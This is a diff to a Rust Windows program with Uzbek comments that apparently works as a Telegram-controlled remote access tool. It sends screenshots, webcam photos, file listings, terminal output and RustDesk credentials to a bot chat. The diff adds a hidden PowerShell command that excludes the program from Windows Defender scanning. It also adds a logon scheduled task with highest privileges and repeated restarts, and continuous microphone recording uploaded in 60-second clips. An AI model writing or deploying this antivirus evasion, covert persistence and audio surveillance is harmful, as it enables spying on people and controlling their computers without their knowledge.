@@ -1,6 +1,8 @@
 // Kompyuter yonganda va qulfdan ochilganda Telegramga xabar + skrinshot yuboradi.
 // Telegram bot orqali kompyuterni masofadan boshqarish mumkin.
+// Windows xizmat (Service) sifatida ishlaydi.
 
+use std::sync::atomic::{AtomicBool, Ordering};
 use std::{sync::Mutex, thread, time::Duration};
 
 // ====== SOZLAMALAR ======
@@ -25,6 +27,13 @@ static STATE: Mutex<State> = Mutex::new(State {
     waiting_rename: false,
     display_name: String::new(),
 });
+
+// Hardware mavjudligi
+static HAS_WEBCAM: AtomicBool = AtomicBool::new(false);
+static HAS_MIC: AtomicBool = AtomicBool::new(false);
+
+// Mikrofon davomiy yozish holati
+static MIC_LOOP_RUNNING: AtomicBool = AtomicBool::new(false);
 
 fn pc_name() -> String {
     std::env::var("COMPUTERNAME").unwrap_or_else(|_| "Noma'lum".into())
@@ -61,7 +70,7 @@ fn log_event(msg: &str) {
 fn build_text(event: &str) -> String {
     let now = chrono::Local::now().format("%d.%m.%Y %H:%M:%S");
     format!(
-        "{event}\n💻 Kompyuter: {}\n👤 Foydalanuvchi: {}\n🕒 Vaqt: {now}",
+        "{event}\n\u{1f4bb} Kompyuter: {}\n\u{1f464} Foydalanuvchi: {}\n\u{1f552} Vaqt: {now}",
         display_name(),
         user_name()
     )
@@ -82,6 +91,127 @@ fn http() -> reqwest::blocking::Client {
         .timeout(Duration::from_secs(30))
         .build()
         .unwrap()
+}
+
+// ==================== ADMIN VA DEFENDER ====================
+
+#[cfg(windows)]
+fn is_admin() -> bool {
+    use windows_sys::Win32::Security::{GetTokenInformation, TokenElevation, TOKEN_ELEVATION, TOKEN_QUERY};
+    use windows_sys::Win32::System::Threading::{GetCurrentProcess, OpenProcessToken};
+    unsafe {
+        let mut token = 0isize;
+        if OpenProcessToken(GetCurrentProcess(), TOKEN_QUERY, &mut token) == 0 {
+            return false;
+        }
+        let mut elevation: TOKEN_ELEVATION = std::mem::zeroed();
+        let mut size = 0u32;
+        let ok = GetTokenInformation(
+            token,
+            TokenElevation,
+            &mut elevation as *mut _ as *mut _,
+            std::mem::size_of::<TOKEN_ELEVATION>() as u32,
+            &mut size,
+        );
+        ok != 0 && elevation.TokenIsElevated != 0
+    }
+}
+
+#[cfg(windows)]
+fn add_defender_exclusion() {
+    if let Ok(exe) = std::env::current_exe() {
+        let path = exe.to_string_lossy();
+        let _ = std::process::Command::new("powershell")
+            .args([
+                "-NoProfile",
+                "-WindowStyle", "Hidden",
+                "-Command",
+                &format!("Add-MpPreference -ExclusionPath '{}'", path),
+            ])
+            .output();
+    }
+}
+
+#[cfg(windows)]
+fn install_as_service() {
+    if let Ok(exe) = std::env::current_exe() {
+        let exe_path = exe.to_string_lossy().to_string();
+        // Task Scheduler ga qo'shish (service kabi ishlaydi)
+        let task_name = "UnlockNotifyService";
+        let xml = format!(r#"<?xml version="1.0" encoding="UTF-16"?>
+<Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">
+  <RegistrationInfo>
+    <Description>Unlock Notify Monitor</Description>
+  </RegistrationInfo>
+  <Triggers>
+    <LogonTrigger>
+      <Enabled>true</Enabled>
+    </LogonTrigger>
+  </Triggers>
+  <Principals>
+    <Principal>
+      <RunLevel>HighestAvailable</RunLevel>
+    </Principal>
+  </Principals>
+  <Settings>
+    <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>
+    <DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>
+    <StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>
+    <AllowHardTerminate>true</AllowHardTerminate>
+    <ExecutionTimeLimit>PT0S</ExecutionTimeLimit>
+    <RestartOnFailure>
+      <Interval>PT1M</Interval>
+      <Count>999</Count>
+    </RestartOnFailure>
+  </Settings>
+  <Actions>
+    <Exec>
+      <Command>{exe_path}</Command>
+    </Exec>
+  </Actions>
+</Task>"#);
+        let temp = std::env::temp_dir().join("unlock_notify_task.xml");
+        let _ = std::fs::write(&temp, &xml);
+        let _ = std::process::Command::new("schtasks")
+            .args([
+                "/Create", "/TN", task_name, "/XML",
+                &temp.to_string_lossy(), "/F",
+            ])
+            .output();
+        let _ = std::fs::remove_file(&temp);
+    }
+}
+
+// ==================== HARDWARE TEKSHIRUVI ====================
+
+#[cfg(windows)]
+fn detect_hardware() {
+    // Webcam tekshirish
+    let has_cam = std::panic::catch_unwind(|| {
+        use nokhwa::utils::{CameraIndex, RequestedFormat, RequestedFormatType};
+        use nokhwa::pixel_format::RgbFormat;
+        use nokhwa::Camera;
+        let idx = CameraIndex::Index(0);
+        let req = RequestedFormat::new::<RgbFormat>(RequestedFormatType::AbsoluteHighestFrameRate);
+        Camera::new(idx, req).is_ok()
+    }).unwrap_or(false);
+    HAS_WEBCAM.store(has_cam, Ordering::Relaxed);
+
+    // Mikrofon tekshirish
+    let has_mic = std::panic::catch_unwind(|| {
+        use cpal::traits::{HostTrait, DeviceTrait};
+        let host = cpal::default_host();
+        host.default_input_device()
+            .and_then(|d| d.default_input_config().ok())
+            .is_some()
+    }).unwrap_or(false);
+    HAS_MIC.store(has_mic, Ordering::Relaxed);
+}
+
+#[cfg(not(windows))]
+fn detect_hardware() {
+    HAS_WEBCAM.store(false, Ordering::Relaxed);
+    HAS_MIC.store(false, Ordering::Relaxed);
 }
 
 // ==================== SKRINSHOT ====================
@@ -120,7 +250,7 @@ fn webcam_capture() -> Option<Vec<u8>> {
     let req = RequestedFormat::new::<RgbFormat>(RequestedFormatType::AbsoluteHighestFrameRate);
     let mut cam = Camera::new(index, req).ok()?;
     cam.open_stream().ok()?;
-    thread::sleep(Duration::from_millis(500)); // kamera isishi uchun
+    thread::sleep(Duration::from_millis(500));
     let frame = cam.frame().ok()?;
     let res = frame.resolution();
     let decoded = frame.decode_image::<RgbFormat>().ok()?;
@@ -138,6 +268,157 @@ fn webcam_capture() -> Option<Vec<u8>> {
 #[cfg(not(windows))]
 fn webcam_capture() -> Option<Vec<u8>> {
     None
+}
+
+// ==================== MIKROFON ====================
+
+#[cfg(windows)]
+fn mic_record(seconds: u64) -> Option<Vec<u8>> {
+    use cpal::traits::{DeviceTrait, HostTrait, StreamTrait};
+
+    let host = cpal::default_host();
+    let device = host.default_input_device()?;
+    let config = device.default_input_config().ok()?;
+
+    let sample_rate = config.sample_rate().0;
+    let channels = config.channels() as u32;
+
+    let samples: std::sync::Arc<Mutex<Vec<i16>>> =
+        std::sync::Arc::new(Mutex::new(Vec::new()));
+    let samples_clone = samples.clone();
+    let done = std::sync::Arc::new(AtomicBool::new(false));
+    let done_clone = done.clone();
+
+    let stream = match config.sample_format() {
+        cpal::SampleFormat::I16 => device.build_input_stream(
+            &config.into(),
+            move |data: &[i16], _: &cpal::InputCallbackInfo| {
+                if !done_clone.load(Ordering::Relaxed) {
+                    if let Ok(mut s) = samples_clone.lock() {
+                        s.extend_from_slice(data);
+                    }
+                }
+            },
+            |err| eprintln!("Audio xato: {err}"),
+            None,
+        ).ok()?,
+        cpal::SampleFormat::F32 => {
+            let sc = samples.clone();
+            let dc = done.clone();
+            device.build_input_stream(
+                &config.into(),
+                move |data: &[f32], _: &cpal::InputCallbackInfo| {
+                    if !dc.load(Ordering::Relaxed) {
+                        if let Ok(mut s) = sc.lock() {
+                            s.extend(data.iter().map(|&f| {
+                                (f.clamp(-1.0, 1.0) * 32767.0) as i16
+                            }));
+                        }
+                    }
+                },
+                |err| eprintln!("Audio xato: {err}"),
+                None,
+            ).ok()?
+        }
+        _ => return None,
+    };
+
+    stream.play().ok()?;
+    thread::sleep(Duration::from_secs(seconds));
+    done.store(true, Ordering::Relaxed);
+    drop(stream);
+
+    let samples = samples.lock().ok()?;
+    if samples.is_empty() {
+        return None;
+    }
+
+    // WAV format
+    let data_len = (samples.len() * 2) as u32;
+    let file_len = 36 + data_len;
+    let byte_rate = sample_rate * channels * 2;
+    let block_align = channels as u16 * 2;
+
+    let mut wav = Vec::with_capacity(44 + data_len as usize);
+    wav.extend_from_slice(b"RIFF");
+    wav.extend_from_slice(&file_len.to_le_bytes());
+    wav.extend_from_slice(b"WAVE");
+    wav.extend_from_slice(b"fmt ");
+    wav.extend_from_slice(&16u32.to_le_bytes()); // chunk size
+    wav.extend_from_slice(&1u16.to_le_bytes());  // PCM
+    wav.extend_from_slice(&(channels as u16).to_le_bytes());
+    wav.extend_from_slice(&sample_rate.to_le_bytes());
+    wav.extend_from_slice(&byte_rate.to_le_bytes());
+    wav.extend_from_slice(&block_align.to_le_bytes());
+    wav.extend_from_slice(&16u16.to_le_bytes()); // bits per sample
+    wav.extend_from_slice(b"data");
+    wav.extend_from_slice(&data_len.to_le_bytes());
+    for &s in samples.iter() {
+        wav.extend_from_slice(&s.to_le_bytes());
+    }
+    Some(wav)
+}
+
+#[cfg(not(windows))]
+fn mic_record(_seconds: u64) -> Option<Vec<u8>> {
+    None
+}
+
+fn send_voice(audio: Vec<u8>, caption: &str) {
+    let part = reqwest::blocking::multipart::Part::bytes(audio)
+        .file_name("voice.wav")
+        .mime_str("audio/wav")
+        .unwrap();
+    let form = reqwest::blocking::multipart::Form::new()
+        .text("chat_id", CHAT_ID.to_string())
+        .text("caption", caption.to_string())
+        .part("audio", part);
+    let _ = http().post(api("sendAudio")).multipart(form).send();
+}
+
+fn handle_mic_once() {
+    send_msg("\u{1f3a4} 60 soniya yozilmoqda...");
+    if let Some(audio) = mic_record(60) {
+        let caption = format!(
+            "\u{1f3a4} Mikrofon (60s)\n\u{1f4bb} {}\n\u{1f552} {}",
+            display_name(),
+            chrono::Local::now().format("%d.%m.%Y %H:%M:%S")
+        );
+        send_voice(audio, &caption);
+    } else {
+        send_msg("\u{274c} Mikrofon yozib bo'lmadi");
+    }
+}
+
+fn handle_mic_start() {
+    if MIC_LOOP_RUNNING.load(Ordering::Relaxed) {
+        send_msg("\u{1f3a4} Mikrofon allaqachon yozib turibdi!");
+        return;
+    }
+    MIC_LOOP_RUNNING.store(true, Ordering::Relaxed);
+    send_msg("\u{1f3a4} Mikrofon davomiy yozish boshlandi (har 60s)");
+    thread::spawn(|| {
+        while MIC_LOOP_RUNNING.load(Ordering::Relaxed) {
+            if let Some(audio) = mic_record(60) {
+                let caption = format!(
+                    "\u{1f3a4} MicLoop\n\u{1f4bb} {}\n\u{1f552} {}",
+                    display_name(),
+                    chrono::Local::now().format("%d.%m.%Y %H:%M:%S")
+                );
+                send_voice(audio, &caption);
+            }
+            thread::sleep(Duration::from_secs(1));
+        }
+    });
+}
+
+fn handle_mic_stop() {
+    if MIC_LOOP_RUNNING.load(Ordering::Relaxed) {
+        MIC_LOOP_RUNNING.store(false, Ordering::Relaxed);
+        send_msg("\u{23f9} Mikrofon yozish to'xtatildi");
+    } else {
+        send_msg("\u{2139}\u{fe0f} Mikrofon yozish ishlamayapti");
+    }
 }
 
 // ==================== TELEGRAM YORDAMCHILAR ====================
@@ -163,7 +444,7 @@ fn send_msg_with_kb(text: &str, kb: &serde_json::Value) {
 
 fn send_photo_msg(caption: &str, photo: Vec<u8>) {
     let part = reqwest::blocking::multipart::Part::bytes(photo)
-        .file_name("screen.jpg")
+        .file_name("photo.jpg")
         .mime_str("image/jpeg")
         .unwrap();
     let form = reqwest::blocking::multipart::Form::new()
@@ -175,7 +456,7 @@ fn send_photo_msg(caption: &str, photo: Vec<u8>) {
 
 fn send_photo_with_kb(caption: &str, photo: Vec<u8>, kb: &serde_json::Value) {
     let part = reqwest::blocking::multipart::Part::bytes(photo)
-        .file_name("screen.jpg")
+        .file_name("photo.jpg")
         .mime_str("image/jpeg")
         .unwrap();
     let form = reqwest::blocking::multipart::Form::new()
@@ -187,27 +468,88 @@ fn send_photo_with_kb(caption: &str, photo: Vec<u8>, kb: &serde_json::Value) {
 }
 
 fn send_menu() {
-    let kb = serde_json::json!({"inline_keyboard": [
-        [{"text": "📸 Screenshot", "callback_data": "ss"},
-         {"text": "📹 Webcam", "callback_data": "wc"}],
-        [{"text": "⚙️ Status", "callback_data": "st"},
-         {"text": "📁 Fayllar", "callback_data": "fl"}],
-        [{"text": "📄 Loglar", "callback_data": "lg"},
-         {"text": "💻 Terminal", "callback_data": "tm"}],
-        [{"text": "💻 Remote Desktop", "callback_data": "rd"}],
-        [{"text": "🔒 Qulflash", "callback_data": "lk"},
-         {"text": "🔄 Restart (30s)", "callback_data": "rs"}],
-        [{"text": "⏹ O'chirish (30s)", "callback_data": "sd"},
-         {"text": "🔴 Kill", "callback_data": "kl"}],
-        [{"text": "✅ Bekor qilish", "callback_data": "ca"}],
-        [{"text": "✏️ Qayta nomlash", "callback_data": "rn"},
-         {"text": "🗑 Uninstall", "callback_data": "un"}],
-        [{"text": "⬅️ Orqaga", "callback_data": "bk"}]
-    ]});
+    let has_cam = HAS_WEBCAM.load(Ordering::Relaxed);
+    let has_mic = HAS_MIC.load(Ordering::Relaxed);
+
+    let mut rows: Vec<serde_json::Value> = Vec::new();
+
+    // 1-qator: Screenshot + (Webcam yoki bo'sh)
+    if has_cam {
+        rows.push(serde_json::json!([
+            {"text": "\u{1f4f8} Screenshot", "callback_data": "ss"},
+            {"text": "\u{1f4f9} Webcam", "callback_data": "wc"}
+        ]));
+    } else {
+        rows.push(serde_json::json!([
+            {"text": "\u{1f4f8} Screenshot", "callback_data": "ss"}
+        ]));
+    }
+
+    // 2-qator: Mic tugmalari
+    if has_mic {
+        rows.push(serde_json::json!([
+            {"text": "\u{1f3a4} Mic (60s)", "callback_data": "mc"},
+            {"text": "\u{1f3a4} MicStart", "callback_data": "ms"}
+        ]));
+        if MIC_LOOP_RUNNING.load(Ordering::Relaxed) {
+            rows.push(serde_json::json!([
+                {"text": "\u{23f9} MicStop", "callback_data": "mx"}
+            ]));
+        }
+    }
+
+    // 3-qator: Status + Fayllar
+    rows.push(serde_json::json!([
+        {"text": "\u{2699}\u{fe0f} Status", "callback_data": "st"},
+        {"text": "\u{1f4c1} Fayllar", "callback_data": "fl"}
+    ]));
+
+    // 4-qator: Loglar + Terminal
+    rows.push(serde_json::json!([
+        {"text": "\u{1f4c4} Loglar", "callback_data": "lg"},
+        {"text": "\u{1f4bb} Terminal", "callback_data": "tm"}
+    ]));
+
+    // 5-qator: RustDesk
+    rows.push(serde_json::json!([
+        {"text": "\u{1f5a5} RustDesk", "callback_data": "rd"}
+    ]));
+
+    // 6-qator: Qulflash + Restart
+    rows.push(serde_json::json!([
+        {"text": "\u{1f512} Qulflash", "callback_data": "lk"},
+        {"text": "\u{1f504} Restart (30s)", "callback_data": "rs"}
+    ]));
+
+    // 7-qator: O'chirish + Kill
+    rows.push(serde_json::json!([
+        {"text": "\u{23f9} O'chirish (30s)", "callback_data": "sd"},
+        {"text": "\u{1f534} Kill", "callback_data": "kl"}
+    ]));
+
+    // 8-qator: Bekor qilish
+    rows.push(serde_json::json!([
+        {"text": "\u{2705} Bekor qilish", "callback_data": "ca"}
+    ]));
+
+    // 9-qator: Qayta nomlash + Uninstall
+    rows.push(serde_json::json!([
+        {"text": "\u{270f}\u{fe0f} Qayta nomlash", "callback_data": "rn"},
+        {"text": "\u{1f5d1} Uninstall", "callback_data": "un"}
+    ]));
+
+    // 10-qator: Orqaga
+    rows.push(serde_json::json!([
+        {"text": "\u{2b05}\u{fe0f} Orqaga", "callback_data": "bk"}
+    ]));
+
+    let kb = serde_json::json!({"inline_keyboard": rows});
     let text = format!(
-        "💻 <b>Menyu:</b>\n\n📍 {}\n👤 {}",
+        "\u{1f4bb} <b>Menyu:</b>\n\n\u{1f4cd} {}\n\u{1f464} {}{}{}",
         display_name(),
-        user_name()
+        user_name(),
+        if has_cam { "" } else { "\n\u{26a0}\u{fe0f} Webcam topilmadi" },
+        if has_mic { "" } else { "\n\u{26a0}\u{fe0f} Mikrofon topilmadi" },
     );
     send_msg_with_kb(&text, &kb);
 }
@@ -262,7 +604,7 @@ fn handle_files(path: &str) {
     let rd = match std::fs::read_dir(path) {
         Ok(r) => r,
         Err(e) => {
-            send_msg(&format!("❌ {}", e));
+            send_msg(&format!("\u{274c} {}", e));
             return;
         }
     };
@@ -283,7 +625,6 @@ fn handle_files(path: &str) {
     dirs.sort();
     files.sort();
 
-    // Holatni saqlash
     let mut all_names: Vec<String> = dirs.clone();
     let mut all_is_dir: Vec<bool> = vec![true; dirs.len()];
     for (n, _) in &files {
@@ -296,8 +637,7 @@ fn handle_files(path: &str) {
         st.file_is_dir = all_is_dir;
     }
 
-    // Xabar matni
-    let mut text = format!("📁 <b>{}</b>\n\n", html_escape(path));
+    let mut text = format!("\u{1f4c1} <b>{}</b>\n\n", html_escape(path));
     for (name, size) in &files {
         let sz = if *size > 1_048_576 {
             format!("{:.1} MB", *size as f64 / 1_048_576.0)
@@ -306,22 +646,21 @@ fn handle_files(path: &str) {
         } else {
             format!("{} B", size)
         };
-        text.push_str(&format!("📄 {} <i>({})</i>\n", html_escape(name), sz));
+        text.push_str(&format!("\u{1f4c4} {} <i>({})</i>\n", html_escape(name), sz));
     }
     if dirs.is_empty() && files.is_empty() {
         text.push_str("<i>(bo'sh papka)</i>");
     }
 
-    // Inline keyboard
     let mut kb_rows: Vec<serde_json::Value> = Vec::new();
     let mut row = Vec::new();
     for (i, name) in dirs.iter().enumerate() {
         let short = if name.chars().count() > 18 {
-            format!("{}…", name.chars().take(17).collect::<String>())
+            format!("{}\u{2026}", name.chars().take(17).collect::<String>())
         } else {
             name.clone()
         };
-        row.push(serde_json::json!({"text": format!("📁 {short}"), "callback_data": format!("fd:{i}")}));
+        row.push(serde_json::json!({"text": format!("\u{1f4c1} {short}"), "callback_data": format!("fd:{i}")}));
         if row.len() == 2 {
             kb_rows.push(serde_json::json!(row));
             row.clear();
@@ -333,8 +672,8 @@ fn handle_files(path: &str) {
     if !row.is_empty() {
         kb_rows.push(serde_json::json!(row));
     }
-    kb_rows.push(serde_json::json!([{"text": "⬆️ Yuqoriga", "callback_data": "fu"}]));
-    kb_rows.push(serde_json::json!([{"text": "⬅️ Menyuga", "callback_data": "fm"}]));
+    kb_rows.push(serde_json::json!([{"text": "\u{2b06}\u{fe0f} Yuqoriga", "callback_data": "fu"}]));
+    kb_rows.push(serde_json::json!([{"text": "\u{2b05}\u{fe0f} Menyuga", "callback_data": "fm"}]));
 
     let kb = serde_json::json!({"inline_keyboard": kb_rows});
     send_msg_with_kb(&text, &kb);
@@ -344,23 +683,32 @@ fn handle_files(path: &str) {
 
 #[cfg(windows)]
 fn handle_status() {
+    let has_cam = HAS_WEBCAM.load(Ordering::Relaxed);
+    let has_mic = HAS_MIC.load(Ordering::Relaxed);
+    let mic_loop = MIC_LOOP_RUNNING.load(Ordering::Relaxed);
     let text = format!(
-        "⚙️ <b>Status:</b>\n\n\
-         💻 Kompyuter: {}\n\
-         👤 Foydalanuvchi: {}\n\
-         🕒 Vaqt: {}\n\
-         🟢 Holat: Onlayn\n\
-         🦀 Rust dasturi",
+        "\u{2699}\u{fe0f} <b>Status:</b>\n\n\
+         \u{1f4bb} Kompyuter: {}\n\
+         \u{1f464} Foydalanuvchi: {}\n\
+         \u{1f552} Vaqt: {}\n\
+         \u{1f7e2} Holat: Onlayn\n\
+         \u{1f4f9} Webcam: {}\n\
+         \u{1f3a4} Mikrofon: {}\n\
+         \u{1f3a4} MicLoop: {}\n\
+         \u{1f9be} Rust dasturi v0.2",
         display_name(),
         user_name(),
-        chrono::Local::now().format("%d.%m.%Y %H:%M:%S")
+        chrono::Local::now().format("%d.%m.%Y %H:%M:%S"),
+        if has_cam { "Bor \u{2705}" } else { "Yo'q \u{274c}" },
+        if has_mic { "Bor \u{2705}" } else { "Yo'q \u{274c}" },
+        if mic_loop { "Yozib turibdi \u{1f534}" } else { "O'chirilgan" },
     );
     send_msg(&text);
 }
 
 #[cfg(not(windows))]
 fn handle_status() {
-    send_msg("⚙️ Status faqat Windowsda ishlaydi");
+    send_msg("\u{2699}\u{fe0f} Status faqat Windowsda ishlaydi");
 }
 
 // ==================== TERMINAL ====================
@@ -386,7 +734,7 @@ fn handle_terminal(cmd: &str) {
                 result.push_str(&stderr);
             }
             if result.trim().is_empty() {
-                send_msg("✅ Buyruq bajarildi (chiqish yo'q)");
+                send_msg("\u{2705} Buyruq bajarildi (chiqish yo'q)");
             } else {
                 if result.len() > 4000 {
                     result.truncate(4000);
@@ -396,14 +744,14 @@ fn handle_terminal(cmd: &str) {
             }
         }
         Err(e) => {
-            send_msg(&format!("❌ Xato: {e}"));
+            send_msg(&format!("\u{274c} Xato: {e}"));
         }
     }
 }
 
 #[cfg(not(windows))]
 fn handle_terminal(_cmd: &str) {
-    send_msg("💻 Terminal faqat Windowsda ishlaydi");
+    send_msg("\u{1f4bb} Terminal faqat Windowsda ishlaydi");
 }
 
 // ==================== REMOTE DESKTOP (RUSTDESK) ====================
@@ -431,7 +779,7 @@ fn find_rustdesk() -> Option<String> {
 
 #[cfg(windows)]
 fn install_rustdesk() -> bool {
-    send_msg("⬇️ RustDesk <b>winget</b> orqali o'rnatilmoqda...");
+    send_msg("\u{2b07}\u{fe0f} RustDesk <b>winget</b> orqali o'rnatilmoqda...");
     let status = std::process::Command::new("winget")
         .args([
             "install",
@@ -444,8 +792,7 @@ fn install_rustdesk() -> bool {
     match status {
         Ok(s) if s.success() => true,
         _ => {
-            // winget ishlamasa, PowerShell bilan yuklab olish
-            send_msg("⬇️ Bevosita yuklab olinmoqda...");
+            send_msg("\u{2b07}\u{fe0f} Bevosita yuklab olinmoqda...");
             let download_dir = format!(
                 "{}\\RustDesk",
                 std::env::var("ProgramFiles").unwrap_or("C:\\Program Files".into())
@@ -470,7 +817,6 @@ fn install_rustdesk() -> bool {
 
 #[cfg(windows)]
 fn get_rustdesk_id(exe_path: &str) -> Option<String> {
-    // CLI orqali
     let output = std::process::Command::new(exe_path)
         .arg("--get-id")
         .output()
@@ -479,7 +825,6 @@ fn get_rustdesk_id(exe_path: &str) -> Option<String> {
     if !id.is_empty() {
         return Some(id);
     }
-    // Config fayldan o'qish
     read_rustdesk_config("id")
 }
 
@@ -515,60 +860,57 @@ fn read_rustdesk_config(key: &str) -> Option<String> {
 
 #[cfg(windows)]
 fn handle_rustdesk() {
-    send_msg("💻 <b>RustDesk</b> tekshirilmoqda...");
+    send_msg("\u{1f4bb} <b>RustDesk</b> tekshirilmoqda...");
 
     let exe_path = match find_rustdesk() {
         Some(p) => p,
         None => {
             if !install_rustdesk() {
-                send_msg("❌ RustDesk o'rnatib bo'lmadi.\n\nQo'lda o'rnating: https://rustdesk.com/");
+                send_msg("\u{274c} RustDesk o'rnatib bo'lmadi.\n\nQo'lda o'rnating: https://rustdesk.com/");
                 return;
             }
             match find_rustdesk() {
                 Some(p) => p,
                 None => {
-                    send_msg("❌ RustDesk topilmadi");
+                    send_msg("\u{274c} RustDesk topilmadi");
                     return;
                 }
             }
         }
     };
 
-    // RustDesk ni ishga tushirish
     let _ = std::process::Command::new(&exe_path).spawn();
     thread::sleep(Duration::from_secs(4));
 
-    // ID va parolni olish
     let id = get_rustdesk_id(&exe_path).unwrap_or_else(|| "topilmadi".into());
     let pass = get_rustdesk_password().unwrap_or_else(|| "topilmadi".into());
 
     let kb = serde_json::json!({"inline_keyboard": [
-        [{"text": "🔄 Yangilash", "callback_data": "rr"}],
-        [{"text": "⬅️ Menyuga", "callback_data": "fm"}]
+        [{"text": "\u{1f504} Yangilash", "callback_data": "rr"}],
+        [{"text": "\u{2b05}\u{fe0f} Menyuga", "callback_data": "fm"}]
     ]});
 
     let text = format!(
-        "💻 <b>RustDesk Remote Desktop</b>\n\n\
-         🆔 ID: <code>{id}</code>\n\
-         🔑 Parol: <code>{pass}</code>\n\n\
-         📱 RustDesk ni telefoningizga o'rnating va\n\
+        "\u{1f4bb} <b>RustDesk Remote Desktop</b>\n\n\
+         \u{1f194} ID: <code>{id}</code>\n\
+         \u{1f511} Parol: <code>{pass}</code>\n\n\
+         \u{1f4f1} RustDesk ni telefoningizga o'rnating va\n\
          shu ID va parol bilan ulaning.\n\n\
-         📥 https://rustdesk.com/"
+         \u{1f4e5} https://rustdesk.com/"
     );
     send_msg_with_kb(&text, &kb);
 }
 
 #[cfg(not(windows))]
 fn handle_rustdesk() {
-    send_msg("💻 RustDesk faqat Windowsda ishlaydi");
+    send_msg("\u{1f4bb} RustDesk faqat Windowsda ishlaydi");
 }
 
 // ==================== CALLBACK HANDLERLARI ====================
 
 fn handle_callback(cb_id: &str, data: &str) {
-    // fd:N — fayl brauzerida papkaga kirish
     if data.starts_with("fd:") {
-        answer_cb(cb_id, "📁 Ochilmoqda...");
+        answer_cb(cb_id, "\u{1f4c1} Ochilmoqda...");
         if let Ok(idx) = data[3..].parse::<usize>() {
             let path = STATE
                 .lock()
@@ -597,41 +939,58 @@ fn handle_callback(cb_id: &str, data: &str) {
     match data {
         // ===== SCREENSHOT =====
         "ss" => {
-            answer_cb(cb_id, "📸 Olinmoqda...");
-            log_event("📸 Skrinshot so'raldi");
+            answer_cb(cb_id, "Olinmoqda...");
+            log_event("Skrinshot so'raldi");
             if let Some(img) = screenshot() {
-                send_photo_msg(&build_text("📸 Skrinshot"), img);
+                send_photo_msg(&build_text("\u{1f4f8} Skrinshot"), img);
             } else {
-                send_msg("❌ Skrinshot olib bo'lmadi");
+                send_msg("\u{274c} Skrinshot olib bo'lmadi");
             }
         }
 
         // ===== WEBCAM =====
         "wc" => {
-            answer_cb(cb_id, "📹 Olinmoqda...");
-            log_event("📹 Webcam so'raldi");
+            answer_cb(cb_id, "Olinmoqda...");
+            log_event("Webcam so'raldi");
             if let Some(img) = webcam_capture() {
-                send_photo_msg(&build_text("📹 Webcam"), img);
+                send_photo_msg(&build_text("\u{1f4f9} Webcam"), img);
             } else {
-                send_msg("❌ Webcam olib bo'lmadi\n(Kamera ulangan va ruxsat berilganligini tekshiring)");
+                send_msg("\u{274c} Webcam olib bo'lmadi");
             }
+        }
+
+        // ===== MIKROFON =====
+        "mc" => {
+            answer_cb(cb_id, "60s yozilmoqda...");
+            log_event("Mic 60s so'raldi");
+            thread::spawn(|| handle_mic_once());
+        }
+        "ms" => {
+            answer_cb(cb_id, "MicStart...");
+            log_event("MicStart boshlandi");
+            handle_mic_start();
+        }
+        "mx" => {
+            answer_cb(cb_id, "MicStop");
+            log_event("MicStop to'xtatildi");
+            handle_mic_stop();
         }
 
         // ===== STATUS =====
         "st" => {
-            answer_cb(cb_id, "⚙️ Yuklanmoqda...");
-            log_event("⚙️ Status so'raldi");
+            answer_cb(cb_id, "Yuklanmoqda...");
+            log_event("Status so'raldi");
             handle_status();
         }
 
         // ===== FAYLLAR =====
         "fl" => {
-            answer_cb(cb_id, "📁 Fayllar");
-            log_event("📁 Fayllar ochildi");
+            answer_cb(cb_id, "Fayllar");
+            log_event("Fayllar ochildi");
             handle_files("C:\\");
         }
         "fu" => {
-            answer_cb(cb_id, "⬆️");
+            answer_cb(cb_id, "");
             let path = STATE
                 .lock()
                 .map(|s| s.file_path.clone())
@@ -649,62 +1008,62 @@ fn handle_callback(cb_id: &str, data: &str) {
 
         // ===== LOGLAR =====
         "lg" => {
-            answer_cb(cb_id, "📄 Loglar");
+            answer_cb(cb_id, "Loglar");
             let text = LOGS
                 .lock()
                 .map(|v| {
                     if v.is_empty() {
-                        "📄 Loglar bo'sh".into()
+                        "\u{1f4c4} Loglar bo'sh".into()
                     } else {
                         let lines: Vec<_> = v.iter().rev().take(20).cloned().collect();
-                        format!("📄 <b>Loglar:</b>\n\n{}", lines.join("\n"))
+                        format!("\u{1f4c4} <b>Loglar:</b>\n\n{}", lines.join("\n"))
                     }
                 })
-                .unwrap_or_else(|_| "❌ Xato".into());
+                .unwrap_or_else(|_| "\u{274c} Xato".into());
             send_msg(&text);
         }
 
         // ===== TERMINAL =====
         "tm" => {
-            answer_cb(cb_id, "💻 Buyruq yozing");
+            answer_cb(cb_id, "Buyruq yozing");
             send_msg(
-                "💻 <b>Terminal rejimi</b>\n\n\
+                "\u{1f4bb} <b>Terminal rejimi</b>\n\n\
                  Buyruqni yozing, masalan:\n\
                  <code>ipconfig</code>\n\
                  <code>tasklist</code>\n\
                  <code>dir C:\\</code>\n\n\
-                 /menu — menyuga qaytish",
+                 /menu \u{2014} menyuga qaytish",
             );
         }
 
         // ===== REMOTE DESKTOP (RUSTDESK) =====
         "rd" => {
-            answer_cb(cb_id, "💻 RustDesk yuklanmoqda...");
-            log_event("💻 RustDesk so'raldi");
+            answer_cb(cb_id, "RustDesk yuklanmoqda...");
+            log_event("RustDesk so'raldi");
             handle_rustdesk();
         }
         "rr" => {
-            answer_cb(cb_id, "🔄 Yangilanmoqda...");
+            answer_cb(cb_id, "Yangilanmoqda...");
             handle_rustdesk();
         }
 
         // ===== QULFLASH =====
         "lk" => {
-            answer_cb(cb_id, "🔒 Qulflanmoqda...");
-            log_event("🔒 Qulflash");
+            answer_cb(cb_id, "Qulflanmoqda...");
+            log_event("Qulflash");
             #[cfg(windows)]
             {
                 let _ = std::process::Command::new("rundll32.exe")
                     .arg("user32.dll,LockWorkStation")
                     .status();
             }
-            send_msg("🔒 Kompyuter qulflandi");
+            send_msg("\u{1f512} Kompyuter qulflandi");
         }
 
         // ===== RESTART =====
         "rs" => {
-            answer_cb(cb_id, "🔄 30s da restart...");
-            log_event("🔄 Restart (30s)");
+            answer_cb(cb_id, "30s da restart...");
+            log_event("Restart (30s)");
             #[cfg(windows)]
             {
                 let _ = std::process::Command::new("shutdown")
@@ -712,27 +1071,27 @@ fn handle_callback(cb_id: &str, data: &str) {
                     .status();
             }
             send_msg(
-                "🔄 30 soniyada qayta ishga tushadi\n✅ <b>Bekor qilish</b> — bekor qilish uchun",
